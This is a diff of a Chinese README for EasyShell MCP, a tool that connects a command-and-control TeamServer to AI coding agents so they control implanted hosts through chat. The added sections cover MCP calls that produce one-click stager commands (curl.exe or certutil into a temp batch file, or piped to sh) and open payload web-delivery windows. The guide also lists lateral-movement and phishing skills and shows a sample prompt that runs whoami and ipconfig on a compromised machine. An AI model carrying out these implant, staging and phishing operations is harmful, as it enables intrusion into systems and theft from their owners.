@@ -1,6 +1,6 @@
 # EasyShell MCP — 最简单使用指南
 
-把 EasyShell TeamServer 接入 Cursor / Claude Code / Codex / DSH，在对话里直接控制上线植入体。
+把 EasyShell TeamServer 接入 Cursor / Claude Code / Codex，在对话里直接控制上线植入体。
 
 ---
 
@@ -11,7 +11,7 @@
 | TeamServer | 已启动，浏览器能打开 `http://你的IP:8080` |
 | 账号 | 默认 `admin`，密码首次运行时在控制台或 `logs/` 中查看 |
 | Python | 3.10+，已安装 `pip` |
-| 客户端 | Cursor / Claude Code / Codex CLI / DSH 等支持 MCP 的工具 |
+| 客户端 | Cursor / Claude Code / Codex CLI 等支持 MCP 的工具 |
 
 验证服务可达（无需登录）：
 
@@ -42,64 +42,23 @@ python easyshell_config.py --reinstall
 | **Claude Code** | `~/.claude.json` 项目级 `mcpServers` |
 | **Claude Code** | `~/.claude/settings.json`、`~/.claude/mcp.json` |
 | **Codex** | `~/.codex/config.toml` + 项目 `.codex/config.toml` |
-| **DSH** | `$DSH_HOME/cordis.patch.yml`（home 级 patch，全 profile 生效）+ `$DSH_HOME/skills/` |
 | **Skills** | `.cursor/skills/` + 项目 `AGENTS.md` |
 
 只装部分平台：
 
 ```powershell
-python easyshell_config.py --url http://127.0.0.1:8080 --password <密码> --target cursor,claude,codex,dsh
+python easyshell_config.py --url http://127.0.0.1:8080 --password <密码> --target cursor,claude,codex
 ```
 
-只装 DSH（TeamServer 暂时连不上也能装，复用上次 Token）：
+TeamServer 暂时连不上也能装（复用上次 Token）：
 
 ```powershell
-python easyshell_config.py --target dsh
-python easyshell_config.py --target dsh --from-config
+python easyshell_config.py --target all --from-config
 ```
 
-仅同步 Skills（Cursor + DSH 一起）：`python easyshell_config.py --install-skills`
+仅同步 Skills：`python easyshell_config.py --install-skills`
 
 卸载全部：`python easyshell_config.py --uninstall`
-
----
-
-## DSH（DeepSeek Harness）一键安装
-
-DSH 的 MCP 不读 `mcp.json`，而是读 profile 的 patch 层，所以别的工具装完 DSH 依然「找不见工具」。
-本工具会把一条 `mcp-easyshell` 行写进 **home 级 patch** `$DSH_HOME/cordis.patch.yml`，
-对本机所有 profile（dsh-tui / web / desktop …）一次生效：
-
-```yaml
-- insert:
-    - id: mcp-easyshell
-      name: '@deepseek-ai/dsh-mcp-client'
-      config:
-        serverName: easyshell
-        transport: stdio
-        command: 'python'                     # 或 'py' / 你的解释器绝对路径
-        args: ['<安装目录>/easyshell-mcp/server.py']
-        env: { EASYSHELL_URL: '...', EASYSHELL_TOKEN: '...' }
-```
-
-| 行为 | 说明 |
-|------|------|
-| 工具名 | `mcp__easyshell__easyshell_exec_cmd`（DSH 固定 `mcp__<server>__<tool>` 命名） |
-| 生效 | `patchReload: live` 的 profile（dsh-tui 等）**热重载，装完即用，不用重启** |
-| 校验 | 安装后自动跑 `dsh --profile dsh-tui --dump-config`，确认 patch 真被组合（`--no-dsh-verify` 可跳过） |
-| 自定义位置 | `--dsh-home <路径>`（默认 `$DSH_HOME`，否则 `~/.dsh`） |
-| 幂等 | 重复安装只保留一份；文件里别人的 patch 行不会被删 |
-| 卸载 | `--uninstall` 或 `--target dsh` + 手工删块；文件会留 `[]`（**空文件会让 dsh 启动失败**，故不删文件） |
-| Skills | 同一步把 6 个 skill 装到 `$DSH_HOME/skills/<名>/SKILL.md`，会话里直接可见 |
-
-避坑：
-
-- 别手改 `$DSH_HOME/profiles/*/cordis.yml`（每次启动都会被重写），要改就改 `cordis.patch.yml`。
-- patch 里新增插件**必须**写成 `- insert:` 列表；直接写 `- id: xxx` 只会被当成「覆盖已存在条目」并报 `entry not found`。
-- DSH 会清洗 MCP 子进程环境（丢掉 `*TOKEN*`/`*KEY*`/`DSH_*`），所以 Token 是显式写在 `config.env` 里的，
-  不是靠继承环境变量。
-- 改 DSH 相关代码后跑一次回归自测（离线、不碰真实 `$DSH_HOME`）：
-  `python easyshell-mcp\tests\test_dsh_patch.py`
 
 ---
 
@@ -110,10 +69,9 @@ DSH 的 MCP 不读 `mcp.json`，而是读 profile 的 patch 层，所以别的�
 | Cursor | 设置 → MCP → `easyshell` 绿色 |
 | Claude Code | 重启后输入 `/mcp`，应有 `easyshell_*` 工具 |
 | Codex | 重启 CLI，输入 `/mcp` 或问模型能否调用 easyshell 工具 |
-| DSH | 直接问「列出所有在线植入体」；看工具名应是 `mcp__easyshell__easyshell_list_clients`。没出现就重跑 `--target dsh`，它自带 `--dump-config` 校验 |
 
-DSH 排障一句话版：**工具名以 `mcp__easyshell__` 开头＝装好了**；只有 `easyshell_*` 一个都看不见，说明 patch 没被组合，跑
-`dsh --profile dsh-tui --dump-config | Select-String easyshell` 看条目在不在。
+排障一句话版：**`/mcp` 里能看到 `easyshell_*` ＝装好了**；一个都看不见就重跑
+`python easyshell_config.py --target all --from-config`（复用已保存 Token，不需要重新登录）。
 
 ---
 
@@ -127,7 +85,39 @@ DSH 排障一句话版：**工具名以 `mcp__easyshell__` 开头＝装好了**�
 对 uid=xxx 执行 whoami 和 ipconfig，合并成一条命令
 ```
 
-Agent 会自动调用 `easyshell_*` MCP 工具（DSH 里是 `mcp__easyshell__easyshell_*`，用法一致）。
+Agent 会自动调用 `easyshell_*` MCP 工具（Cursor / Claude Code / Codex 通用，WebShell 是 `webshell_*`，同一个 server）。
+
+---
+
+## 新目标上线：一键上线命令（15 分钟窗口）
+
+控制台的「一键上线」命令现在 MCP 也能直接出，不用再点 Web 复制：
+
+```
+easyshell_list_listeners()                          # 先看有哪个运行中的监听器
+easyshell_oneclick_command("0.0.0.0:8080", "windows")   # 出命令（顺手开窗）
+easyshell_oneclick_command("0.0.0.0:8080", "linux")
+easyshell_listener_stage_unlock("0.0.0.0:8080", 900)    # 只开窗、不出命令
+```
+
+- 命令形态与控制台完全一致：Windows 落 `%TEMP%\<随机名>.bat`（`curl.exe`，失败回退
+  `certutil`），Linux `|sh`，macOS `bash -c`；路径取系统设置 `one_click_stage_path`（默认 `/file`）。
+- **窗口默认 900 秒（15 分钟），上限 3600**；只存在内存里，TeamServer 重启即失效。
+  过期后目标拉脚本会 **404**，所以要**每次重新获取**（`easyshell_oneclick_command` 会重新开窗）。
+- 系统设置开了「监听器一键上线（永久）」(`one_click_stage_enabled`) 就不需要窗口，工具会自动跳过开窗。
+- KCP/UDP、DNS、OSS 没有 curl/certutil 能拉的 HTTP 端点，不支持一键命令，用 `easyshell_gen_payload`。
+
+## Web 投递：没开窗口下载就是 404
+
+投递端口的下载默认是关的（服务端 `gatedWebDeliveryBytesHandler` → `http.NotFound`）：
+系统设置 `webdelivery_anonymous_enabled` 关着、又没有该端口的临时窗口时，`GET /<文件名>` 直接 404。
+
+```
+easyshell_start_webdelivery("websocket://c2:443", "windows", "amd64", "8088")
+#   → 默认顺手 temp-unlock 900 秒，返回下载 URL + 到期时间
+easyshell_webdelivery_control("temp-unlock", "8088", 1800)   # 过期后重新放行（可指定时长）
+easyshell_webdelivery_control("temp-revoke", "8088")         # 提前收回
+```
 
 ---
 
@@ -172,19 +162,23 @@ easyshell_screen_history_delete(id)     #    清理归档
 
 ## 加载 Skills
 
-`--reinstall` 已自动同步到 `.cursor/skills/`（Cursor）与 `$DSH_HOME/skills/`（DSH）。也可手动 `@` 引用：
+`--reinstall` 已自动同步到 `.cursor/skills/`。也可手动 `@` 引用：
 
-| Skill | 仓库内权威源 |
+| Skill | 包内权威源（一份，`--install-skills` 直接从这装） |
 |-------|------|
-| easyshell-mcp | `easyshell-mcp/easyshell-mcp/skill.md` |
-| easyshell-real | `easyshell-mcp/easyshell-real/skill.md` |
-| easyshell-lateral | `easyshell-mcp/easyshell-lateral/skill.md` |
-| easyshell-phishing | `easyshell-mcp/easyshell-phishing/skill.md` |
-| easyshell-payload | `easyshell-mcp/easyshell-payload/skill.md` |
+| easyshell-c2 | `skill/easyshell-c2.md` |
+| easyshell-mcp | `skill/easyshell-mcp.md` |
+| easyshell-real | `skill/easyshell-real.md` |
+| easyshell-lateral | `skill/easyshell-lateral.md` |
+| easyshell-phishing | `skill/easyshell-phishing.md` |
+| easyshell-payload | `skill/easyshell-payload.md` |
 | easyshell-pentest | `skill/easyshell-pentest.md` |
 
-Codex / Claude / DSH 也会读取项目根目录 `AGENTS.md` 中的技能索引；
-DSH 的 skill 是 `<dshHome>/skills/<名>/SKILL.md` bundle（frontmatter 必须含 `name` + `description`，本仓库已就绪）。
+> 以前在 `easyshell-mcp/<name>/skill.md` 还留过一套同名副本，两边各改一次必然漂移，已删除；
+> 现在只有 `skill/` 一份。
+
+Codex / Claude 也会读取项目根目录 `AGENTS.md` 中的技能索引；
+Cursor 的 skill 是 `.cursor/skills/<名>/SKILL.md`（frontmatter 含 `name` + `description`，本仓库已就绪）。
 
 ---
 
@@ -194,20 +188,24 @@ DSH 的 skill 是 `<dshHome>/skills/<名>/SKILL.md` bundle（frontmatter 必须�
 easyshell-package/
 ├── README.md
 ├── easyshell-mcp/
-│   ├── server.py
-│   ├── easyshell_api.py
-│   ├── easyshell_config.py      # 多平台一键配置（含 DSH patch 层）
+│   ├── server.py                # 工具注册 + easyshell_* 实现
+│   ├── easyshell_api.py         # TeamServer API 客户端（AES-GCM + RSA-OAEP）
+│   ├── easyshell_config.py      # 多平台一键配置（Cursor / Claude / Codex + skills 安装）
+│   ├── webshell_api.py          # WebShell（原 MoreLian）RPC 客户端
+│   ├── webshell_tools.py        # webshell_* 21 个工具
+│   ├── mcp_compat.py            # mcp 1.x/2.x 入口兼容
 │   ├── pentest_common.py        # 脚本公共 API（TARGET_HOME/target_path 等）
-│   ├── tests/                   # 离线回归（DSH patch、gophish 工具）
-│   ├── easyshell-mcp/           # MCP 工具与 API 映射 skill
-│   ├── easyshell-real/
-│   ├── easyshell-lateral/
-│   ├── easyshell-phishing/
-│   └── easyshell-payload/       # 载荷生成与 Web 投递
-├── skill/easyshell-pentest.md
-├── memory/
-└── easyshell_screenshots/   # MCP 截屏落盘（运行时生成于 MCP 工作目录；可用 EASYSHELL_SCREENSHOT_DIR 指定）
+│   ├── requirements.txt
+│   ├── config.example           # 真实 config 由 --reinstall 生成（含 token，已被 .gitignore 排除）
+│   └── tests/                   # 离线回归（gophish / 一键上线 / webshell 工具）
+├── skill/                       # 技能权威源：easyshell-{c2,mcp,real,lateral,phishing,payload,pentest}.md
+├── memory/                      # 经验沉淀（运维 / 隧道）
+└── (运行时生成) easyshell_screenshots/   # MCP 截屏落盘；可用 EASYSHELL_SCREENSHOT_DIR 指定
 ```
+
+发布到下游（例如 CyberStrikeAI 的 `plugins/easyshell-package/`）时只带
+`easyshell-mcp/` 的 10 个运行时文件 + `skill/` + `memory/` + README，
+**不带** `config`（含 token）、`tests/`、`__pycache__`、截屏产物。
 
 ---
 
@@ -275,14 +273,13 @@ gophish_status → create("smtp",…) → send_test_email(1,"me@x.com")
 - 集合接口带尾斜杠（`/api/smtp/`），单对象 `/api/smtp/{id}`；`campaign` 用 **name** 引用 template/page/smtp/groups
 - 离线回归（假 TeamServer，不需要真服务）：`python easyshell-mcp\tests\test_gophish_tools_offline.py`
 
-详细 SOP：`easyshell-mcp/easyshell-phishing/skill.md`
+详细 SOP：`skill/easyshell-phishing.md`
 
 ---
 
 ## 更多文档
 
 - TeamServer：`easyshell_server/docs/USAGE.md`
-- 内网横向：`easyshell-mcp/easyshell-lateral/easyshell-mcp-guide.md`
+- 内网横向：`skill/easyshell-lateral.md`
 - 隧道方法论：`memory/easyshell-tunnel-lessons.md`
-- DSH 接入踩坑：`memory/easyshell-dsh-lessons.md`
 - 实战复盘：`memory/easyshell-ops-lessons.md`
